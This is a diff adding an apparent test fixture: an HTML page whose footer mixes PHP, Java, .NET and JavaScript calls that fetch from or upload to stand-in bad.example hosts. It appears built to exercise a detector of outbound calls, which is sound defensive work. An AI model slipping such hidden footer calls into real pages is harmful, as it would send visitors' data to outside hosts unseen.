@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#145)</title></head>
+<body>
+<footer>
+  <?php
+  Http::send('GET', "https://m145-send-get.bad.example/g");
+  Http::send('POST', "https://m145-send-post.bad.example/o");
+  ?>
+  // Java leftover
+  URI u = new URI("https://m145-newuri.bad.example/u");
+  // .NET leftovers
+  await client.UploadStringAsync("https://m145-uploadstringasync.bad.example/s", "body");
+  <script>
+  fetch("https://m145-priority-high.bad.example/h", {priority: "high"});
+  fetch("https://m145-priority-low.bad.example/l", {priority: 'low'});
+  </script>
+</footer>
+</body>
+</html>
